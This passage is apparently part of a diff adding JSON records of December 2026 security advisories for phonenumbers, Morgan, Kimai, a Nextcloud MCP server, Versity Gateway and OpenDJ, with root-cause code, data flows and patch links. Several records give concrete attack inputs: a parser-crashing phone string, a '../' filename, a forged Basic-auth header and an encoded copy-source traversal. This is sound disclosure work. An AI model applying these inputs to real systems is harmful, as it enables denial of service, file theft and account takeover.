number.GetItalianLeadingZero() && number.GetNumberOfLeadingZeros() > 0 {\n        zeros := make([]byte, number.GetNumberOfLeadingZeros())\n        for i := range zeros {\n            zeros[i] = '0'\n        }\n        nationalNumber.Write(zeros)\n    }\n    ...\n```\n\n`NumberOfLeadingZeros` is the generated accessor for the `optional int32 number_of_leading_zeros` field of the `PhoneNumber` proto (`phonenumber.pb.go`). `proto.Unmarshal` accepts any 32-bit value for this field. The `> 0` guard added in v1.8.0 prevents the `makeslice: len out of range` panic that a negative value used to trigger, but there is still **no upper bound**: any positive value up to `0x7fffffff` reaches `make([]byte, n)` directly.\n\nData flow for a hostile serialized `PhoneNumber` with `italian_leading_zero=true` and `number_of_leading_zeros = 200*1024*1024`:\n\n1. `proto.Unmarshal` decodes the 15-byte wire message into a `*phonenumbers.PhoneNumber` with the attacker's field values intact.\n2. Application calls `phonenumbers.Format(received, phonenumbers.E164)` (or `IsValidNumber`, `GetNumberType`, …).\n3. `Format` → `GetNationalSignificantNumber(received)`.\n4. `received.GetItalianLeadingZero()` is `true` and `received.GetNumberOfLeadingZeros()` is `20",
+      "publishedAt": "2026-12-07T22:57:50Z",
+      "updatedAt": "2026-12-07T22:57:54Z",
+      "url": "https://github.com/advisories/GHSA-4h7c-rcfg-mqmw",
+      "references": [
+        "https://github.com/nyaruka/phonenumbers/security/advisories/GHSA-4h7c-rcfg-mqmw",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-81492",
+        "https://github.com/nyaruka/phonenumbers/pull/269",
+        "https://github.com/nyaruka/phonenumbers/commit/be30c4cfc1ff5ff9b9213fadaee54e12a5e55a1c",
+        "https://github.com/nyaruka/phonenumbers/commit/f8908146a0f52100a499a3e940a6243a1d5b1a6a",
+        "https://github.com/nyaruka/phonenumbers/releases/tag/v1.8.1",
+        "https://github.com/nyaruka/phonenumbers/releases/tag/v2.0.4",
+        "https://github.com/advisories/GHSA-4h7c-rcfg-mqmw"
+      ],
+      "patchUrls": [
+        "https://github.com/nyaruka/phonenumbers/pull/269",
+        "https://github.com/nyaruka/phonenumbers/commit/be30c4cfc1ff5ff9b9213fadaee54e12a5e55a1c",
+        "https://github.com/nyaruka/phonenumbers/commit/f8908146a0f52100a499a3e940a6243a1d5b1a6a"
+      ],
+      "packages": [
+        {
+          "ecosystem": "go",
+          "name": "github.com/nyaruka/phonenumbers",
+          "lt": "1.8.1",
+          "id": "CVE-2026-81492",
+          "ghsaId": "GHSA-4h7c-rcfg-mqmw",
+          "cve": "CVE-2026-81492",
+          "cwe": "CWE-400",
+          "sev": "medium",
+          "note": "phonenumbers: Unbounded allocation in Format()/IsValidNumber() via untrusted PhoneNumber.NumberOfLeadingZeros"
+        },
+        {
+          "ecosystem": "go",
+          "name": "github.com/nyaruka/phonenumbers/v2",
+          "ge": "2.0.0",
+          "lt": "2.0.4",
+          "id": "CVE-2026-81492",
+          "ghsaId": "GHSA-4h7c-rcfg-mqmw",
+          "cve": "CVE-2026-81492",
+          "cwe": "CWE-400",
+          "sev": "medium",
+          "note": "phonenumbers: Unbounded allocation in Format()/IsValidNumber() via untrusted PhoneNumber.NumberOfLeadingZeros"
+        }
+      ],
+      "kev": false,
+      "epss": 0
+    },
+    {
+      "id": "CVE-2026-81193",
+      "ghsaId": "GHSA-374v-j3m9-frpm",
+      "cve": "CVE-2026-81193",
+      "cwe": "CWE-248",
+      "sev": "high",
+      "summary": "phonenumbers: Remote panic in Parse() via crafted RFC3966 input with `tel:` after `;phone-context=`",
+      "description": "### Summary\n`phonenumbers.Parse()` panics with `slice bounds out of range` when given an RFC3966-style string in which the literal `tel:` appears *after* the `;phone-context=` parameter. `buildNationalNumberForParsing` locates the two markers with independent `strings.Index` calls and then slices `input[idx(\"tel:\")+4 : idx(\";phone-context=\")]` without checking their relative order, so a start index greater than the end index crashes the goroutine. Because `Parse()` is the library's primary entry point for raw user-supplied strings, any handler that calls it on untrusted input without a `recover()` can be terminated by a single ~25-byte request.\n\n### Details\n**Affected versions:** `<= v1.8.0` and `>= 2.0.0, < 2.0.4`\n\nRoot cause is in `phonenumberutil.go` (named `phonenumbers.go` prior to v1.8.0), function `buildNationalNumberForParsing`, lines 2839–2864 in v1.8.0:\n\n```go\nindexOfPhoneContext := strings.Index(numberToParse, RFC3966_PHONE_CONTEXT)\n\nphoneContext := extractPhoneContext(numberToParse, indexOfPhoneContext)\nif indexOfPhoneContext >= 0 && !isPhoneContextValid(phoneContext) {\n    return ErrNotANumber\n}\nif indexOfPhoneContext > 0 {\n    ...\n    indexOfRfc3966Prefix := strings.Index(numberToParse, RFC3966_PREFIX)  // \"tel:\"\n    indexOfNationalNumber := 0\n    if indexOfRfc3966Prefix >= 0 {\n        indexOfNationalNumber = indexOfRfc3966Prefix + len(RFC3966_PREFIX)\n    }\n    nationalNumber.WriteString(numberToParse[indexOfNationalNumber:indexOfPhoneContext])\n}\n```\n\nData flow for the input `\"5;phone-context=+1;tel:x\"`:\n\n1. `indexOfPhoneContext = 1` (position of `;phone-context=`).\n2. `extractPhoneContext` returns `\"+1\"` (the substring between `=` and the next `;`).\n3. `isPhoneContextValid(\"+1\")` returns `true` — `\"+1\"` matches `RFC3966_GLOBAL_NUMBER_DIGITS_PATTERN` — so the guard added for CVE-2025-10954 does **not** reject the input.\n4. `indexOfPhoneContext > 0` is satisfied by the single leading byte.\n5. `strings.Index(numberToParse, \"tel:\")` returns `19` (the `tel:` inside the trailing parameter), so `indexOfNationalNumber = 23`.\n6. The slice expression evaluates to `numberToParse[23:1]`, and the Go runtime panics: `runtime error: slice bounds out of range [23:1]`.\n\nThe `isPhoneContextValid` check introduced in v1.2.2 (commit `0479e35`, CVE-2025-10954 / GHSA-fmjh-f678-cv3x) validates only the *value* of the `phone-context` parameter; it does not enforce that `tel:` — if present — precedes `;phone-context=`. Because trailing RFC3966 parameters after a val",
+      "publishedAt": "2026-12-07T22:56:46Z",
+      "updatedAt": "2026-12-07T22:56:49Z",
+      "url": "https://github.com/advisories/GHSA-374v-j3m9-frpm",
+      "references": [
+        "https://github.com/nyaruka/phonenumbers/security/advisories/GHSA-374v-j3m9-frpm",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-81193",
+        "https://github.com/nyaruka/phonenumbers/pull/268",
+        "https://github.com/nyaruka/phonenumbers/commit/be30c4cfc1ff5ff9b9213fadaee54e12a5e55a1c",
+        "https://github.com/nyaruka/phonenumbers/commit/d8822927a23f06bbe0fd2fa786540452a08c2487",
+        "https://github.com/nyaruka/phonenumbers/releases/tag/v1.8.1",
+        "https://github.com/nyaruka/phonenumbers/releases/tag/v2.0.4",
+        "https://github.com/advisories/GHSA-374v-j3m9-frpm"
+      ],
+      "patchUrls": [
+        "https://github.com/nyaruka/phonenumbers/pull/268",
+        "https://github.com/nyaruka/phonenumbers/commit/be30c4cfc1ff5ff9b9213fadaee54e12a5e55a1c",
+        "https://github.com/nyaruka/phonenumbers/commit/d8822927a23f06bbe0fd2fa786540452a08c2487"
+      ],
+      "packages": [
+        {
+          "ecosystem": "go",
+          "name": "github.com/nyaruka/phonenumbers",
+          "lt": "1.8.1",
+          "id": "CVE-2026-81193",
+          "ghsaId": "GHSA-374v-j3m9-frpm",
+          "cve": "CVE-2026-81193",
+          "cwe": "CWE-248",
+          "sev": "high",
+          "note": "phonenumbers: Remote panic in Parse() via crafted RFC3966 input with `tel:` after `;phone-context=`"
+        },
+        {
+          "ecosystem": "go",
+          "name": "github.com/nyaruka/phonenumbers/v2",
+          "ge": "2.0.0",
+          "lt": "2.0.4",
+          "id": "CVE-2026-81193",
+          "ghsaId": "GHSA-374v-j3m9-frpm",
+          "cve": "CVE-2026-81193",
+          "cwe": "CWE-248",
+          "sev": "high",
+          "note": "phonenumbers: Remote panic in Parse() via crafted RFC3966 input with `tel:` after `;phone-context=`"
+        }
+      ],
+      "kev": false,
+      "epss": 0
+    },
+    {
+      "id": "CVE-2026-77284",
+      "ghsaId": "GHSA-c57w-9q2x-54pc",
+      "cve": "CVE-2026-77284",
+      "cwe": "CWE-22",
+      "sev": "high",
+      "summary": "Morgan: Path traversal via attacker-controlled filenames and URLs from a package index",
+      "description": "### Impact\nMorgan's `mirror` command trusts the `filename` and `url` fields returned by a\npackage index without validation. A malicious or compromised index — or a\nnetwork attacker able to tamper with index responses — can supply a filename\ncontaining path separators or `..`, or a non-HTTP download URL, causing Morgan\nto write attacker-controlled content to arbitrary locations outside the index\ndirectory.\n\nWhen mirroring, Morgan reads the PEP 691 Simple API JSON from the configured\nindex and, for each file, builds a destination path by joining the index path,\nthe package name, and the index-supplied filename:\n\n```python\nfilepath = os.path.join(self.index_path, requirement.name, fileinfo[\"filename\"])\n```\n\nThe filename is used as-is. A crafted filename such as `../../evil-1.0.tar.gz`\nsurvives `packaging`'s sdist/wheel filename parsing and directs the subsequent\ndownload to write outside the intended directory. Because the write can target\nfiles such as a user's shell profile, a cron directory, or a Python\n`site-packages` directory, this can escalate to arbitrary code execution with\nthe privileges of the user running the mirror. Separately, the download step\nhonors whatever scheme the index provides in the `url` field: a `file://` URL\ncauses Morgan to copy a local file into the index, disclosing its contents.\n\nExploitation requires control of, or the ability to tamper with, the package\nindex that the victim mirrors from. Deployments that mirror from the default\nindex (pypi.org) over HTTPS are not exposed to arbitrary third parties, since\nPyPI validates its own filenames and TLS prevents tampering; the risk applies\nto users mirroring from untrusted, internal, or third-party indexes, or facing\na man-in-the-middle.\n\n### Patches\nThe vulnerability is fixed in **0.15.0**; all versions up to and including\n0.14.4 are affected. Users should upgrade to 0.15.0 or later. The fix:\n\n1. Rejects filenames that contain path separators (`/`, `\\`), the Windows drive\n   and NTFS alternate-data-stream separator (`:`), NUL bytes, or that consist\n   only of dots, before building the target path.\n2. Adds a containment check: the resolved target path (`os.path.realpath`) must\n   remain inside the package's directory within the index\n   (`os.path.commonpath`), independent of platform-specific path quirks.\n3. Restricts download URLs to the `http` and `https` schemes.\n\n### Workarounds\nUsers who cannot upgrade immediately should mirror only from trusted indexes\nreached over HTTPS (e.g. p",
+      "publishedAt": "2026-12-07T22:55:38Z",
+      "updatedAt": "2026-12-07T22:55:40Z",
+      "url": "https://github.com/advisories/GHSA-c57w-9q2x-54pc",
+      "references": [
+        "https://github.com/python-morgan/morgan/security/advisories/GHSA-c57w-9q2x-54pc",
+        "https://github.com/python-morgan/morgan/commit/d10c6a433df45d903f40069fe87dcadd9734f82e",
+        "https://github.com/python-morgan/morgan/releases/tag/v0.15.0",
+        "https://github.com/advisories/GHSA-c57w-9q2x-54pc"
+      ],
+      "patchUrls": [
+        "https://github.com/python-morgan/morgan/commit/d10c6a433df45d903f40069fe87dcadd9734f82e"
+      ],
+      "packages": [
+        {
+          "ecosystem": "pip",
+          "name": "morgan",
+          "lt": "0.15.0",
+          "id": "CVE-2026-77284",
+          "ghsaId": "GHSA-c57w-9q2x-54pc",
+          "cve": "CVE-2026-77284",
+          "cwe": "CWE-22",
+          "sev": "high",
+          "note": "Morgan: Path traversal via attacker-controlled filenames and URLs from a package index"
+        }
+      ],
+      "kev": false,
+      "epss": 0
+    },
+    {
+      "id": "CVE-2026-63008",
+      "ghsaId": "GHSA-9cxw-hp3c-637x",
+      "cve": "CVE-2026-63008",
+      "cwe": "CWE-89",
+      "sev": "medium",
+      "summary": "Kimai: DQL Injection via unsanitized search term meta-field name in SearchHelper",
+      "description": "### Summary\n\nThe `SearchHelper` class in Kimai interpolates user-controlled meta-field names from search terms directly into DQL (Doctrine Query Language) queries without sanitization. When a search term is formatted as `FIELDNAME:VALUE`, the `FIELDNAME` portion is parsed by `SearchTermPart` and used as-is to construct DQL subquery aliases via string concatenation in `sprintf()`.\n\n### Details\n\n**Affected file:** `src/Repository/Search/SearchHelper.php`\n\nThe vulnerable code constructs a DQL subquery using unsanitized user input:\n\n`$metaName` is obtained from `SearchTermPart::getField()` which returns raw user input (everything before the `:` in a search term, split by spaces). No validation ensures the value is a valid DQL identifier.\n\n### PoC\n\n_A PoC was provided, but removed for security reasons._\n\n### Impact\n\n1. **Denial of Service** — Any authenticated user can cause errors (log entries) in all search API endpoints by injecting special characters (`.`, `,`, `(`, `)`, `'`, `-`, etc.) into meta-field search terms\n2. **DQL manipulation** — User-controlled input is interpolated directly into DQL query strings without parameterization\n3. **Error-based information disclosure** — In development mode, error responses may leak DQL structure, entity class names, and database schema details\n\n## Solution\n\n- The DQL identifier is now generated, no user input will be used\n\nSee [https://www.kimai.org/en/security/ghsa-9cxw-hp3c-637x](https://www.kimai.org/en/security/ghsa-9cxw-hp3c-637x) for more information.",
+      "publishedAt": "2026-12-07T22:55:11Z",
+      "updatedAt": "2026-12-07T22:55:15Z",
+      "url": "https://github.com/advisories/GHSA-9cxw-hp3c-637x",
+      "references": [
+        "https://github.com/kimai/kimai/security/advisories/GHSA-9cxw-hp3c-637x",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-63008",
+        "https://github.com/kimai/kimai/pull/5971",
+        "https://github.com/kimai/kimai/commit/a2c1c71cfca58bd276dc1a91fb3c7654311a766a",
+        "https://github.com/kimai/kimai/commit/bed9fe3ae3a578c8e63d2eccbbc2722398168c57",
+        "https://github.com/kimai/kimai/releases/tag/2.60.0",
+        "https://www.kimai.org/en/security/ghsa-9cxw-hp3c-637x",
+        "https://github.com/advisories/GHSA-9cxw-hp3c-637x"
+      ],
+      "patchUrls": [
+        "https://github.com/kimai/kimai/pull/5971",
+        "https://github.com/kimai/kimai/commit/a2c1c71cfca58bd276dc1a91fb3c7654311a766a",
+        "https://github.com/kimai/kimai/commit/bed9fe3ae3a578c8e63d2eccbbc2722398168c57"
+      ],
+      "packages": [
+        {
+          "ecosystem": "composer",
+          "name": "kimai/kimai",
+          "lt": "2.60.0",
+          "id": "CVE-2026-63008",
+          "ghsaId": "GHSA-9cxw-hp3c-637x",
+          "cve": "CVE-2026-63008",
+          "cwe": "CWE-89",
+          "sev": "medium",
+          "note": "Kimai: DQL Injection via unsanitized search term meta-field name in SearchHelper"
+        }
+      ],
+      "kev": false,
+      "epss": 0
+    },
+    {
+      "id": "CVE-2026-62970",
+      "ghsaId": "GHSA-x88r-fhx7-52h6",
+      "cve": "CVE-2026-62970",
+      "cwe": "CWE-306",
+      "sev": "high",
+      "summary": "Nextcloud MCP Server: Unauthenticated cross-user scope tampering & disclosure on the user-management API (`/users/{id}/scopes` & `/access`)",
+      "description": "### Summary\nThe management endpoints `PATCH /api/v1/users/{user_id}/scopes` and `GET /api/v1/users/{user_id}/access` authenticate via `_extract_basic_auth`, which validates **only that the Basic-auth username equals the `{user_id}` path segment — the password is never checked**. An attacker who knows a victim's username (not a secret) sends `Authorization: Basic base64(\"victim:ANYTHING\")` and can: **rewrite the victim's stored MCP app-password scopes** (grant `files.write`/`contacts.write`/… to escalate, or strip them to deny the victim access), and **read the victim's provisioned scopes, loginName and metadata**.\n\nThe real credential validator `_validate_nextcloud_credentials` (an OCS auth round-trip) exists and is used by `provision_app_password` / `delete_app_password` — but is **not** called by these handlers. The asymmetry proves the omission is a bug, not by-design.\n\n### Affected\n`nextcloud_mcp_server/api/access.py` + `api/passwords.py`, HEAD `04b76cc` (v0.126.3).\n\n### Vulnerable code\n`api/passwords.py` `_extract_basic_auth` (lines 150–164) — the only authorization check:\n```python\nif username != path_user_id:\n    return (..., 403)            # the ONLY gate\nreturn username, password, None  # password returned but NEVER validated\n```\n`api/access.py` `update_user_scopes` (line 96) discards the password and proceeds:\n```python\nusername, _, error_response = _extract_basic_auth(request, path_user_id)   # password -> _\n...\nawait storage.update_app_password_scopes(user_id=username, scopes=scopes)  # writes with no credential check\n```\n`update_user_scopes.__code__.co_names` does NOT contain `_validate_nextcloud_credentials` (verified at runtime). By contrast `_validate_nextcloud_credentials` (`passwords.py:190`, an OCS `/cloud/user` auth call) IS invoked by `provision_app_password` (`:385`) and `delete_app_password` (`:525`).\n\n### Reachability (unauthenticated)\nThe routes are mounted on the **main** app (`app.py:2466-2476`). `AuthenticationMiddleware` is added **only** to the separate `browser_app` (`app.py:2701-2703`, mounted at `/app`), NOT the main app. The main app's `BasicAuthMiddleware` (`app.py:623`) is pure pass-through (docstring: credentials are “passed through directly”; it only base64-decodes then `await self.app(...)`, never validates/rejects). So the endpoints are reachable with any / no valid password; the sole gate is the `username == path` string compare.\n\n### PoC (executed)\nThe PoC loads the **verbatim upstream** `access.py` + `passwords.p",
+      "publishedAt": "2026-12-07T22:54:18Z",
+      "updatedAt": "2026-12-07T22:54:21Z",
+      "url": "https://github.com/advisories/GHSA-x88r-fhx7-52h6",
+      "references": [
+        "https://github.com/cbcoutinho/nextcloud-mcp-server/security/advisories/GHSA-x88r-fhx7-52h6",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-62970",
+        "https://github.com/cbcoutinho/nextcloud-mcp-server/pull/974",
+        "https://github.com/cbcoutinho/nextcloud-mcp-server/commit/9739058e94510433a587fdb9fa38aee2d5325e40",
+        "https://github.com/cbcoutinho/nextcloud-mcp-server/releases/tag/v0.126.4",
+        "https://github.com/advisories/GHSA-x88r-fhx7-52h6"
+      ],
+      "patchUrls": [
+        "https://github.com/cbcoutinho/nextcloud-mcp-server/pull/974",
+        "https://github.com/cbcoutinho/nextcloud-mcp-server/commit/9739058e94510433a587fdb9fa38aee2d5325e40"
+      ],
+      "packages": [
+        {
+          "ecosystem": "pip",
+          "name": "nextcloud-mcp-server",
+          "lt": "0.126.4",
+          "id": "CVE-2026-62970",
+          "ghsaId": "GHSA-x88r-fhx7-52h6",
+          "cve": "CVE-2026-62970",
+          "cwe": "CWE-306",
+          "sev": "high",
+          "note": "Nextcloud MCP Server: Unauthenticated cross-user scope tampering & disclosure on the user-management API (`/users/{id}/scopes` & `/access`)"
+        }
+      ],
+      "kev": false,
+      "epss": 0
+    },
+    {
+      "id": "CVE-2026-64854",
+      "ghsaId": "GHSA-h9jm-vfr6-ppcp",
+      "cve": "CVE-2026-64854",
+      "cwe": "CWE-90",
+      "sev": "critical",
+      "summary": "Versity Gateway: Pre-auth LDAP filter injection via access-key-id allows blind extraction of user secret keys",
+      "description": "### Summary\n\nA pre-authentication LDAP filter injection in the LDAP IAM backend allows any unauthenticated network attacker to extract the S3 secret key of any LDAP-backed user (including admin-role users) via a blind boolean oracle, and subsequently authenticate to the gateway as that user with full privileges.\n\n### Details\n\nWhen versitygw is configured with the LDAP IAM backend (`--iam-ldap-*` flags), `LdapIAMService.buildSearchFilter()` interpolates the request's access-key-id directly into an LDAP search filter with no escaping:\n\n```go\n// auth/iam_ldap.go (buildSearchFilter)\nsearchFilter.WriteString(fmt.Sprintf(\"(%v=%v)\", ld.accessAtr, access))\n...\nreturn fmt.Sprintf(\"(&%v)\", searchFilter.String())\n```\nhttps://github.com/versity/versitygw/blob/aa52aa08d712/auth/iam_ldap.go#L159-L168\n\n`ldap.EscapeFilter()` is never called anywhere in the codebase.\n\nThe `access` value is taken from the incoming request **before** any signature is verified, on three independent code paths:\n\n| Path | Source of `access` | Lookup before signature check |\n|---|---|---|\n| Presigned URL | `ctx.Query(\"X-Amz-Credential\")` → [`ParsePresignedURIParts` → `ParseCredentials`](https://github.com/versity/versitygw/blob/aa52aa08d712/s3api/utils/presign-auth-reader.go#L118) | [`presign-auth.go` `acct.getAccount()`](https://github.com/versity/versitygw/blob/aa52aa08d712/s3api/middlewares/presign-auth.go#L59), 19 lines before `CheckPresignedSignature` |\n| Browser POST | form field `x-amz-credential` → `ParseCredentials` | [`object-post-auth.go` `acct.getAccount()`](https://github.com/versity/versitygw/blob/aa52aa08d712/s3api/middlewares/object-post-auth.go#L167), before `SignPostPolicy` comparison |\n| `Authorization` header | `Credential=` → `ParseCredentials` | [`authentication.go` `acct.getAccount()`](https://github.com/versity/versitygw/blob/aa52aa08d712/s3api/middlewares/authentication.go#L92) |\n\n[`ParseCredentials()`](https://github.com/versity/versitygw/blob/aa52aa08d712/s3api/utils/auth-reader.go#L215-L235) only `strings.Split`s on `/` and validates the date/service/terminal components — **the access-key-id component (`creds[0]`) is accepted with no character-set restriction**. On the presigned-URL and POST-form paths the access string may therefore contain `(`, `)`, `=`, `*`, `&`, `|`, `!`. (The `Authorization`-header path strips `=` during header parsing, which blocks full sub-filter injection there but still permits `*` for wildcard user enumeration.)\n\n`getAccount()` falls through",
+      "publishedAt": "2026-12-07T22:48:48Z",
+      "updatedAt": "2026-12-07T22:48:52Z",
+      "url": "https://github.com/advisories/GHSA-h9jm-vfr6-ppcp",
+      "references": [
+        "https://github.com/versity/versitygw/security/advisories/GHSA-h9jm-vfr6-ppcp",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-64854",
+        "https://github.com/versity/versitygw/commit/9ac52cd5c7fe210db5d2323f7cff65d3c76c9f6e",
+        "https://github.com/versity/versitygw/releases/tag/v1.7.0",
+        "https://github.com/advisories/GHSA-h9jm-vfr6-ppcp"
+      ],
+      "patchUrls": [
+        "https://github.com/versity/versitygw/commit/9ac52cd5c7fe210db5d2323f7cff65d3c76c9f6e"
+      ],
+      "packages": [
+        {
+          "ecosystem": "go",
+          "name": "github.com/versity/versitygw",
+          "lt": "1.7.0",
+          "id": "CVE-2026-64854",
+          "ghsaId": "GHSA-h9jm-vfr6-ppcp",
+          "cve": "CVE-2026-64854",
+          "cwe": "CWE-90",
+          "sev": "critical",
+          "note": "Versity Gateway: Pre-auth LDAP filter injection via access-key-id allows blind extraction of user secret keys"
+        }
+      ],
+      "kev": false,
+      "epss": 0
+    },
+    {
+      "id": "CVE-2026-64853",
+      "ghsaId": "GHSA-4j3m-92w4-89g3",
+      "cve": "CVE-2026-64853",
+      "cwe": "CWE-22",
+      "sev": "high",
+      "summary": "Versity Gateway: CopyObject/UploadPartCopy object-key path traversal",
+      "description": "## Summary\n\nversitygw validates the `X-Amz-Copy-Source` header with one parser (`utils.ValidateCopySource`) but the POSIX/ScoutFS storage backend re-parses the very same header with a *different* parser (`backend.ParseCopySource`) before joining it onto the on-disk path. The two parsers disagree about where the object key ends versus where the `?versionId=` query suffix begins: the validator URL-decodes the header *first* and then splits on a decoded `?versionId=`, whereas the backend splits on a *raw* (pre-decode) `?versionId=` and then decodes. By percent-encoding the `?versionId=` separator (`%3FversionId%3D`), an attacker makes the validator believe the object key is a short benign string (e.g. `safe`) — so the `IsObjectNameValid` traversal check passes — while the backend folds the entire decoded remainder, including `../` sequences, back into the object key. `backend.posix.CopyObject` then calls `os.Open(filepath.Join(srcBucket, srcObject))` on that key (the process runs with its working directory `chdir`'d to the gateway root), so the resolved path escapes the gateway root and the gateway copies an arbitrary file from the host filesystem into a destination object the attacker controls and can subsequently `GET`.\n\nAny authenticated principal who owns (or has read access to) a single bucket can read any file readable by the gateway process — config files, other tenants' bucket data, TLS private keys, `/etc/passwd`, etc. On common deployments the gateway runs as root (it performs `chown` of created objects), so this is effectively unrestricted host-file disclosure. The identical defect is present on `main` at the time of writing (commit `fa789478d229a09a83ec46da613eb32a32bdcff3`); it is unpatched.\n\n## Affected code (v1.5.0)\n\nThe controller validates the header with `ValidateCopySource` — note it `QueryUnescape`s the whole header **first**, then splits the version suffix on the *decoded* string (`s3api/utils/utils.go`):\n\n```go\nfunc ValidateCopySource(input string) error {\n\tcopysource, err := url.QueryUnescape(input)        // (1) decode FIRST\n\tif err != nil { ... }\n\tbucket, rest, _ := strings.Cut(copysource, \"/\")\n\tif !IsValidBucketName(bucket) { ... }\n\t// cut till the versionId as it's the only query param recognized in copy source\n\tobject, _, _ := strings.Cut(rest, \"?versionId=\")   // (2) split on DECODED \"?versionId=\"\n\tif !IsObjectNameValid(object) {                    // (3) traversal check on the wrong substring\n\t\treturn s3err.GetInvalidArgumentErr(",
+      "publishedAt": "2026-12-07T22:42:44Z",
+      "updatedAt": "2026-12-07T22:42:48Z",
+      "url": "https://github.com/advisories/GHSA-4j3m-92w4-89g3",
+      "references": [
+        "https://github.com/versity/versitygw/security/advisories/GHSA-4j3m-92w4-89g3",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-64853",
+        "https://github.com/versity/versitygw/commit/67aaa80d999f225724c90f8f9f562e4163075580",
+        "https://github.com/versity/versitygw/releases/tag/v1.7.0",
+        "https://github.com/advisories/GHSA-4j3m-92w4-89g3"
+      ],
+      "patchUrls": [
+        "https://github.com/versity/versitygw/commit/67aaa80d999f225724c90f8f9f562e4163075580"
+      ],
+      "packages": [
+        {
+          "ecosystem": "go",
+          "name": "github.com/versity/versitygw",
+          "lt": "1.7.0",
+          "id": "CVE-2026-64853",
+          "ghsaId": "GHSA-4j3m-92w4-89g3",
+          "cve": "CVE-2026-64853",
+          "cwe": "CWE-22",
+          "sev": "high",
+          "note": "Versity Gateway: CopyObject/UploadPartCopy object-key path traversal"
+        }
+      ],
+      "kev": false,
+      "epss": 0
+    },
+    {
+      "id": "CVE-2026-62375",
+      "ghsaId": "GHSA-q4wx-wj4j-4657",
+      "cve": "CVE-2026-62375",
+      "cwe": "CWE-190",
+      "sev": "high",
+      "summary": "OpenDJ Unbounded VLV offset array allocation → memory-exhaustion DoS",
+      "description": "## Summary\n\nA VLV by-offset request carries attacker-controlled `beforeCount`, `afterCount` and `offset` integers. `VLVRequestControl.decode` reads them with no range validation, and the by-offset evaluation computes `count = 1 + beforeCount + afterCount` and allocates `new long[count]` without clamping it to the actual list size. A single crafted search request drives either a multi-gigabyte allocation (`OutOfMemoryError`) or, by overflowing the `int` sum to a negative value, a `NegativeArraySizeException` — faulting the backend search handler.\n\n## Impact\n\nA single VLV search request causes server-side memory exhaustion / request-handler disruption — a denial of service of the directory server. No confidentiality or integrity impact.\n\n## Reachability\n\nThe unclamped allocation exists in both the VLV-index path (`VLVIndex.readRange`) and the **default in-memory sort path** (`EntryContainer.sortByOffset`), the latter used when **no VLV index is configured**. The DoS is therefore reachable in a **default configuration** by any client permitted to run a sorted VLV search (commonly low-privilege or anonymous) — no admin-configured VLV index required.",
+      "publishedAt": "2026-12-07T22:41:50Z",
+      "updatedAt": "2026-12-07T22:41:53Z",
+      "url": "https://github.com/advisories/GHSA-q4wx-wj4j-4657",
+      "references": [
+        "https://github.com/OpenIdentityPlatform/OpenDJ/security/advisories/GHSA-q4wx-wj4j-4657",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-62375",
+        "https://github.com/OpenIdentityPlatform/OpenDJ/commit/5fa8ed760437453c7694ce9e8bd76d21e2f5d683",
+        "https://github.com/OpenIdentityPlatform/OpenDJ/releases/tag/5.1.2",
+        "https://github.com/advisories/GHSA-q4wx-wj4j-4657"
+      ],
+      "patchUrls": [
+        "https://github.com/OpenIdentityPlatform/OpenDJ/commit/5fa8ed760437453c7694ce9e8bd76d21e2f5d683"
+      ],
+      "packages": [
+        {
+          "ecosystem": "maven",
+          "name": "org.openidentityplatform.opendj:opendj-server-legacy",
+          "lt": "5.1.2",
+          "id": "CVE-2026-62375",
+          "ghsaId": "GHSA-q4wx-wj4j-4657",
+          "cve": "CVE-2026-62375",
+          "cwe": "CWE-190",
+          "sev": "high",
+          "note": "OpenDJ Unbounded VLV offset array allocation → memory-exhaustion DoS"
+        }
+      ],
+      "kev": false,
+      "epss": 0
+    },
+    {
+      "id": "CVE-2026-62373",
+      "ghsaId": "GHSA-qj63-3vrg-vcfx",
+      "cve": "CVE-2026-62373",
+      "cwe": "CWE-502",
+      "sev": "medium",
+      "summary": "OpenDJ: OpenAM JMX MBean-argument deserialization without a serial filter",
+      "description": "## Summary\n\nThe CVE-2026-46495 fix scoped its JEP 290 deserialization filter to the JMX authentication credentials only (`jmx.remote.rmi.server.credentials.filter.pattern`). No connector-wide `jmx.remote.rmi.server.serial.filter.pattern` and no JVM-wide `jdk.serialFilter` are configured. As a result, once a client authenticates, the arguments of MBean operations (the `Object[] params` of `invoke()`) are unmarshalled by the JMX/RMI server with no serial filter at all.\n\n## Impact\n\nAn authenticated directory user holding the `JMX_READ` privilege, on a deployment where the JMX connection handler is enabled, can drive native Java deserialization of arbitrary object graphs through MBean operation arguments. With a suitable gadget on the server classpath this can lead to RCE; absent a gadget it is still an unrestricted-deserialization sink (DoS via resource-exhausting graphs). It is the post-authentication continuation of CVE-2026-46495, which closed only the pre-auth credentials slot.\n\n## Preconditions\n\n- JMX connection handler is **disabled by default**.\n- Requires valid credentials **and** the `JMX_READ` privilege (not anonymous, unlike the original CVE).\n- RCE is gadget-dependent.\n\n## Remediation\n\nInstall the connector-wide `jmx.remote.rmi.server.serial.filter.pattern` alongside the credentials filter, allowlisting only the JDK / JMX management types OpenDJ accepts as MBean operation arguments and attribute values, and rejecting everything else with a trailing `!*`:\n\n```\nmaxdepth=20;java.lang.*;java.math.BigInteger;java.math.BigDecimal;java.util.*;javax.management.*;javax.management.openmbean.*;!*\n```",
+      "publishedAt": "2026-12-07T22:41:25Z",
+      "updatedAt": "2026-12-07T22:41:28Z",
+      "url": "https://github.com/advisories/GHSA-qj63-3vrg-vcfx",
+      "references": [
+        "https://github.com/OpenIdentityPlatform/OpenDJ/security/advisories/GHSA-qj63-3vrg-vcfx",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-62373",
+        "https://github.com/OpenIdentityPlatform/OpenDJ/commit/80e9ebd30a966c3d445575b4d20be77f4b7f8dfb",
+        "https://github.com/OpenIdentityPlatform/OpenDJ/releases/tag/5.1.2",
+        "https://github.com/advisories/GHSA-qj63-3vrg-vcfx"
+      ],
+      "patchUrls": [
+        "https://github.com/OpenIdentityPlatform/OpenDJ/commit/80e9ebd30a966c3d445575b4d20be77f4b7f8dfb"
+      ],
+      "packages": [
+        {
+          "ecosystem": "maven",
+          "name": "org.openidentityplatform.opendj:opendj-server-legacy",
+          "lt": "5.1.2",
+          "id": "CVE-2026-62373",
+          "ghsaId": "GHSA-qj63-3vrg-vcfx",
